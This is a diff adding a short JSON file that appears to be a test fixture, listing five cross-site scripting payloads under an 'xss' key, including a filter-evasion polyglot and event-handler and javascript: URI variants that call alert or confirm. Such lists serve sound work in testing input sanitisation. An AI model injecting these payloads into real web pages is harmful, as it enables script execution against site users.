@@ -1,0 +1,9 @@
+{
+  "xss": [
+    "javascript:/*--></title></style></textarea></script></xmp> <svg/onload='+/%22/%2B/onmouseover=1/%2B/[*/[]/+alert(42);//'>",
+    "<img src=x onerror=confirm(1)>",
+    "<script>new Function('alert(1)')()</script>",
+    "<button onauxclick=alert(1)>Click me</button>",
+    "javascript:alert(String.fromCharCode(88,83,83))"
+  ]
+}
